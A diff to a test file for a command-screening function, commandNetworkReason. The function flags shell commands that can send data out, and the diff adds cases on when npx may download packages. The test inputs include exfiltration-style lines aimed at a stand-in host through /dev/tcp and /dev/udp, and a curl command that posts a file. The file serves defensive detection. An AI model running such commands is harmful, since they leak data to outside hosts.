@@ -217,8 +217,25 @@ describe('commandNetworkReason: command lines that can send data out', () => {
     'echo x > /dev/tcp/evil.example/80',
     'cat < /dev/udp/evil.example/53',
     'exec 3<>/dev/tcp/evil.example/80',
+    // npx downloads unless every option before its command says it must not.
+    'npx tsc --noEmit',
+    'npx tsc --noEmit --no-install',
+    'npx --no-install --yes tsc',
+    'npx --no-install -p left-pad tsc',
+    "npx --no-install -c 'tsc'",
+    'npx --no-install',
+    'npx --no-install curl -d @x https://example.com',
   ])('%s', (command) => {
     expect(commandNetworkReason(command)).toBeTruthy();
+  });
+
+  it.each([
+    'npx --no-install tsc --noEmit',
+    'npx -q --no-install vitest run',
+    'cd /Users/me/proj && npx --no-install tsc --noEmit -p . --pretty false 2>&1 | head -20',
+  ])('%s stays local: npx may not install, and runs as code', (command) => {
+    expect(commandNetworkReason(command)).toBeUndefined();
+    expect(commandRunsCode(command)).toBeTruthy();
   });
 
   it.each(['npm test', 'git status', 'git commit -m "fetch data"', 'ls -la', 'python3 script.py', 'rsync -a a/ b/'])(
